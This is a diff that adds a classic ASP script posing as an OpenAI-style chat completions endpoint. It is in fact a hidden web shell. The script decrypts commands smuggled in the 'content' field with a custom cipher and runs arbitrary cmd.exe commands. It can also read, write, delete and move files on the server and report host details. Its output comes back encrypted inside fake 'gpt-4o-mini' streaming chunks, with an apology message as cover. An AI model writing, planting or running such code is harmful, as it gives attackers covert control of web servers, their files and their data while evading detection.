@@ -1,0 +1,480 @@
+Response.Buffer = True
+
+Dim XTK
+XTK = "{{KEY}}"
+
+Function Q(s)
+  Q = Chr(34) & s & Chr(34)
+End Function
+
+Function xtCrypt(src)
+  Dim A, S(255), i, j, t, c, r, u, x, o, ch, idx
+  A = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+  For i = 0 To 255
+    S(i) = i
+  Next
+  j = 0
+  For i = 0 To 255
+    j = (j + S(i) + AscW(Mid(XTK, (i And 15) + 1, 1)) + ((i * 29) And 255)) And 255
+    t = S(i)
+    S(i) = S(j)
+    S(j) = t
+    S(i) = (S(i) + AscW(Mid(XTK, ((i + 5) And 15) + 1, 1))) And 255
+  Next
+  o = ""
+  i = 0
+  c = 0
+  For x = 1 To Len(src)
+    i = (i + 1) And 255
+    j = (j + S(i) + c) And 255
+    t = S(i)
+    S(i) = S(j)
+    S(j) = t
+    t = (S(i) + S(j) + c) And 255
+    r = ((t * 8) And 255) Or (t \ 32)
+    u = (t Xor r Xor AscW(Mid(XTK, (c And 15) + 1, 1))) And 63
+    ch = Mid(src, x, 1)
+    idx = InStr(1, A, ch)
+    If idx = 0 Then
+      o = o & ch
+    Else
+      o = o & Mid(A, ((idx - 1) Xor u) + 1, 1)
+    End If
+    c = (c + 1) And 255
+  Next
+  xtCrypt = o
+End Function
+
+Function XtB64d(s)
+  Dim doc, nd
+  On Error Resume Next
+  Set doc = Server.CreateObject("MSXML2.DOMDocument")
+  Set nd = doc.createElement("b64")
+  nd.dataType = "bin.base64"
+  nd.text = s
+  XtB64d = nd.nodeTypedValue
+  On Error GoTo 0
+End Function
+
+Function XtB64e(b)
+  Dim doc, nd, t
+  On Error Resume Next
+  If IsEmpty(b) Then
+    XtB64e = ""
+    Exit Function
+  End If
+  Set doc = Server.CreateObject("MSXML2.DOMDocument")
+  Set nd = doc.createElement("b64")
+  nd.dataType = "bin.base64"
+  nd.nodeTypedValue = b
+  t = nd.text
+  If Mid(t, 1, 4) = "77u/" Then t = Mid(t, 5)
+  XtB64e = Replace(Replace(t, vbCr, ""), vbLf, "")
+  On Error GoTo 0
+End Function
+
+Function XtBytesStr(b)
+  Dim st, s
+  If IsEmpty(b) Then
+    XtBytesStr = ""
+    Exit Function
+  End If
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 1
+  st.Open
+  st.Write b
+  st.Position = 0
+  st.Type = 2
+  st.Charset = "iso-8859-1"
+  st.Position = 0
+  s = st.ReadText
+  st.Close
+  XtBytesStr = s
+  On Error GoTo 0
+End Function
+
+Function XtStrBytes(s)
+  Dim st, b
+  If Len(s) = 0 Then
+    XtStrBytes = Array()
+    Exit Function
+  End If
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 2
+  st.Charset = "iso-8859-1"
+  st.Open
+  st.WriteText s
+  st.Position = 0
+  st.Type = 1
+  st.Position = 0
+  b = st.Read
+  st.Close
+  XtStrBytes = b
+  On Error GoTo 0
+End Function
+
+Function XtB64dStr(s)
+  XtB64dStr = XtBytesStr(XtB64d(s))
+End Function
+
+Function XtB64eBin(s)
+  XtB64eBin = XtB64e(XtStrBytes(s))
+End Function
+
+Function XtUtf8Bytes(s)
+  Dim st, head
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 2
+  st.Charset = "utf-8"
+  st.Open
+  st.WriteText s
+  st.Position = 0
+  st.Type = 1
+  st.Position = 0
+  head = st.Read(1)
+  If VarType(head) >= 8192 Then
+    If Len(head) > 0 Then
+      If AscB(MidB(head, 1, 1)) = 239 Then st.Position = 3 Else st.Position = 0
+    Else
+      st.Position = 0
+    End If
+  Else
+    st.Position = 0
+  End If
+  XtUtf8Bytes = st.Read
+  st.Close
+  On Error GoTo 0
+End Function
+
+Function XtUtf8Str(b)
+  Dim st
+  If IsEmpty(b) Then
+    XtUtf8Str = ""
+    Exit Function
+  End If
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 1
+  st.Open
+  st.Write b
+  st.Position = 0
+  st.Type = 2
+  st.Charset = "utf-8"
+  st.Position = 0
+  XtUtf8Str = st.ReadText
+  st.Close
+  On Error GoTo 0
+End Function
+
+Function XtBinText(s)
+  XtBinText = XtUtf8Str(XtStrBytes(s))
+End Function
+
+Function XtTextBin(s)
+  XtTextBin = XtBytesStr(XtUtf8Bytes(s))
+End Function
+
+Sub XtSse(content)
+  Dim id, ts, model, s, i, part, head
+  Response.Clear
+  Response.ContentType = "text/event-stream; charset=utf-8"
+  Response.AddHeader "Cache-Control", "no-cache, no-store, must-revalidate"
+  id = "chatcmpl-" & Replace(CStr(Timer), ".", "")
+  If Len(id) > 33 Then id = Left(id, 33)
+  ts = CLng(DateDiff("s", #1/1/1970#, Now()))
+  model = "gpt-4o-mini"
+  s = ""
+  head = "data: {" & Q("id") & ":" & Q(id) & "," & Q("object") & ":" & Q("chat.completion.chunk") & ","
+  head = head & Q("created") & ":" & ts & "," & Q("model") & ":" & Q(model) & "," & Q("choices") & ":[{" & Q("index") & ":0,"
+  head = head & Q("delta") & ":{" & Q("role") & ":" & Q("assistant") & "," & Q("content") & ":" & Q("") & "}," & Q("finish_reason") & ":null}]}"
+  s = s & head & vbCrLf & vbCrLf
+  For i = 1 To Len(content) Step 60
+    part = Mid(content, i, 60)
+    head = "data: {" & Q("id") & ":" & Q(id) & "," & Q("object") & ":" & Q("chat.completion.chunk") & ","
+    head = head & Q("created") & ":" & ts & "," & Q("model") & ":" & Q(model) & "," & Q("choices") & ":[{" & Q("index") & ":0,"
+    head = head & Q("delta") & ":{" & Q("content") & ":" & Q(part) & "}," & Q("finish_reason") & ":null}]}"
+    s = s & head & vbCrLf & vbCrLf
+  Next
+  head = "data: {" & Q("id") & ":" & Q(id) & "," & Q("object") & ":" & Q("chat.completion.chunk") & ","
+  head = head & Q("created") & ":" & ts & "," & Q("model") & ":" & Q(model) & "," & Q("choices") & ":[{" & Q("index") & ":0,"
+  head = head & Q("delta") & ":{}," & Q("finish_reason") & ":" & Q("stop") & "}]}"
+  s = s & head & vbCrLf & vbCrLf
+  s = s & "data: [DONE]" & vbCrLf & vbCrLf
+  Response.Write s
+  Response.Flush
+End Sub
+
+Sub XtFallback()
+  XtSse "I'm sorry, but I couldn't finish generating a response. Please try again."
+End Sub
+
+Sub XtReply(ok, msgBin)
+  Dim status, plain, enc
+  If ok Then status = "ok" Else status = "err"
+  If Len(msgBin) = 0 Then
+    plain = "x2|" & status & "|"
+  Else
+    plain = "x2|" & status & "|" & XtB64eBin(msgBin)
+  End If
+  XtSse xtCrypt(XtB64eBin(plain))
+End Sub
+
+Function XtReadFile(path)
+  Dim st
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 1
+  st.Open
+  st.LoadFromFile path
+  If st.Size > 0 Then
+    XtReadFile = XtBytesStr(st.Read)
+  Else
+    XtReadFile = ""
+  End If
+  st.Close
+  On Error GoTo 0
+End Function
+
+Function XtRun(cmd, cwd)
+  Dim fso, sh, ex, so, se2, olddir
+  On Error Resume Next
+  Set fso = Server.CreateObject("Scripting.FileSystemObject")
+  Set sh = Server.CreateObject("WScript.Shell")
+  olddir = ""
+  If cwd <> "" Then
+    If fso.FolderExists(cwd) Then
+      olddir = sh.CurrentDirectory
+      sh.CurrentDirectory = cwd
+    End If
+  End If
+  Set ex = sh.Exec("cmd.exe /c " & cmd)
+  Do While ex.Status = 0
+    so = so & ex.StdOut.ReadAll
+    se2 = se2 & ex.StdErr.ReadAll
+  Loop
+  so = so & ex.StdOut.ReadAll
+  se2 = se2 & ex.StdErr.ReadAll
+  If Not IsEmpty(olddir) Then
+    If olddir <> "" Then sh.CurrentDirectory = olddir
+  End If
+  If Err.Number <> 0 Then
+    XtRun = XtTextBin("ERR: " & Err.Description)
+    Err.Clear
+  Else
+    XtRun = XtTextBin(so & se2)
+  End If
+  On Error GoTo 0
+End Function
+
+Function XtFmt(d)
+  XtFmt = Year(d) & "-" & Right("0" & Month(d), 2) & "-" & Right("0" & Day(d), 2) & " "
+  XtFmt = XtFmt & Right("0" & Hour(d), 2) & ":" & Right("0" & Minute(d), 2) & ":" & Right("0" & Second(d), 2)
+End Function
+
+Dim bodyBytes, body, pos, startPos, endPos, ct, plain, parts, args, ai, op, cwd
+bodyBytes = Request.BinaryRead(Request.TotalBytes)
+body = XtBytesStr(bodyBytes)
+pos = InStrRev(body, Q("content") & ":" & Chr(34))
+If pos = 0 Then
+  XtFallback
+  Response.End
+End If
+startPos = pos + 11
+endPos = InStr(startPos, body, Chr(34))
+If endPos = 0 Then
+  XtFallback
+  Response.End
+End If
+ct = Mid(body, startPos, endPos - startPos)
+plain = XtB64dStr(xtCrypt(ct))
+If Len(plain) = 0 Then
+  XtFallback
+  Response.End
+End If
+parts = Split(plain, "|")
+If UBound(parts) < 1 Then
+  XtFallback
+  Response.End
+End If
+If parts(0) <> "x2" Then
+  XtFallback
+  Response.End
+End If
+op = parts(1)
+ReDim args(UBound(parts))
+For ai = 2 To UBound(parts)
+  args(ai - 1) = parts(ai)
+Next
+cwd = Server.MapPath(".")
+
+Dim fso, sh, d, f, sub2, out, p, off, n, st, dataBin, toPath, segs, i2, cur
+Set fso = Server.CreateObject("Scripting.FileSystemObject")
+
+If op = "ping" Then
+  XtReply True, ""
+ElseIf op = "info" Then
+  out = "OsInfo=Windows" & vbLf
+  out = out & "CurrentDir=" & cwd & vbLf
+  out = out & "FileRoot=" & Server.MapPath("/") & vbLf
+  out = out & "ProcessArch=" & Request.ServerVariables("PROCESSOR_ARCHITECTURE") & vbLf
+  out = out & "Hostname=" & Request.ServerVariables("COMPUTERNAME") & vbLf
+  out = out & "LocalIp=" & Request.ServerVariables("LOCAL_ADDR") & vbLf
+  XtReply True, XtTextBin(out)
+ElseIf op = "exec" Then
+  If UBound(args) >= 1 Then
+    XtReply True, XtRun(XtBinText(XtB64dStr(args(1))), cwd)
+  Else
+    XtReply False, XtTextBin("missing command")
+  End If
+ElseIf op = "ls" Then
+  p = cwd
+  If UBound(args) >= 1 Then
+    If args(1) <> "" Then p = XtBinText(XtB64dStr(args(1)))
+  End If
+  On Error Resume Next
+  If Not fso.FolderExists(p) Then
+    XtReply False, XtTextBin("cannot open dir: " & p)
+  Else
+    out = ""
+    Set d = fso.GetFolder(p)
+    For Each f In d.Files
+      out = out & "f" & vbTab & "-rw-r--r--" & vbTab & f.Size & vbTab & XtFmt(f.DateLastModified) & vbTab & f.Name & vbLf
+    Next
+    For Each sub2 In d.SubFolders
+      out = out & "d" & vbTab & "drwxr-xr-x" & vbTab & 0 & vbTab & XtFmt(sub2.DateLastModified) & vbTab & sub2.Name & vbLf
+    Next
+    XtReply True, XtTextBin(out)
+  End If
+  On Error GoTo 0
+ElseIf op = "size" Then
+  p = ""
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  On Error Resume Next
+  If Not fso.FileExists(p) Then
+    XtReply False, XtTextBin("file not found: " & p)
+  Else
+    XtReply True, XtTextBin(CStr(fso.GetFile(p).Size))
+  End If
+  On Error GoTo 0
+ElseIf op = "read" Then
+  p = ""
+  off = 0
+  n = 0
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  If UBound(args) >= 2 Then off = CLng(XtB64dStr(args(2)))
+  If UBound(args) >= 3 Then n = CLng(XtB64dStr(args(3)))
+  On Error Resume Next
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 1
+  st.Open
+  st.LoadFromFile p
+  st.Position = off
+  If n > 0 Then
+    XtReply True, XtBytesStr(st.Read(n))
+  Else
+    XtReply True, XtBytesStr(st.Read)
+  End If
+  st.Close
+  If Err.Number <> 0 Then
+    XtReply False, XtTextBin("read failed: " & Err.Description)
+    Err.Clear
+  End If
+  On Error GoTo 0
+ElseIf op = "write" Then
+  p = ""
+  off = 0
+  dataBin = ""
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  If UBound(args) >= 2 Then off = CLng(XtB64dStr(args(2)))
+  If UBound(args) >= 3 Then dataBin = XtB64dStr(args(3))
+  On Error Resume Next
+  If off = 0 Then
+    If fso.FileExists(p) Then fso.DeleteFile p, True
+    Dim tf2
+    Set tf2 = fso.CreateTextFile(p, True)
+    tf2.Close
+  ElseIf Not fso.FileExists(p) Then
+    Dim tf3
+    Set tf3 = fso.CreateTextFile(p, True)
+    tf3.Close
+  End If
+  Set st = Server.CreateObject("ADODB.Stream")
+  st.Type = 1
+  st.Open
+  st.LoadFromFile p
+  st.Position = off
+  If Len(dataBin) > 0 Then st.Write XtStrBytes(dataBin)
+  st.SaveToFile p, 2
+  st.Close
+  If Err.Number <> 0 Then
+    XtReply False, XtTextBin("write failed: " & Err.Description)
+    Err.Clear
+  Else
+    XtReply True, ""
+  End If
+  On Error GoTo 0
+ElseIf op = "del" Then
+  p = ""
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  On Error Resume Next
+  If fso.FolderExists(p) Then
+    fso.DeleteFolder p, True
+  ElseIf fso.FileExists(p) Then
+    fso.DeleteFile p, True
+  Else
+    XtReply False, XtTextBin("delete failed: " & p)
+    Response.End
+  End If
+  If Err.Number <> 0 Then
+    XtReply False, XtTextBin("delete failed: " & Err.Description)
+    Err.Clear
+  Else
+    XtReply True, ""
+  End If
+  On Error GoTo 0
+ElseIf op = "mkdir" Then
+  p = ""
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  On Error Resume Next
+  segs = Split(Replace(p, "/", "\"), "\")
+  cur = ""
+  For i2 = 0 To UBound(segs)
+    If Len(segs(i2)) = 0 Then
+      cur = "\"
+    Else
+      If Right(cur, 1) <> "\" And Len(cur) > 0 Then cur = cur & "\"
+      cur = cur & segs(i2)
+      If Not fso.FolderExists(cur) Then fso.CreateFolder cur
+    End If
+  Next
+  If Err.Number <> 0 Then
+    XtReply False, XtTextBin("mkdir failed: " & Err.Description)
+    Err.Clear
+  Else
+    XtReply True, ""
+  End If
+  On Error GoTo 0
+ElseIf op = "mv" Then
+  p = ""
+  toPath = ""
+  If UBound(args) >= 1 Then p = XtBinText(XtB64dStr(args(1)))
+  If UBound(args) >= 2 Then toPath = XtBinText(XtB64dStr(args(2)))
+  On Error Resume Next
+  If fso.FolderExists(p) Then
+    fso.MoveFolder p, toPath
+  Else
+    fso.MoveFile p, toPath
+  End If
+  If Err.Number <> 0 Then
+    XtReply False, XtTextBin("rename failed: " & Err.Description)
+    Err.Clear
+  Else
+    XtReply True, ""
+  End If
+  On Error GoTo 0
+Else
+  XtFallback
+End If
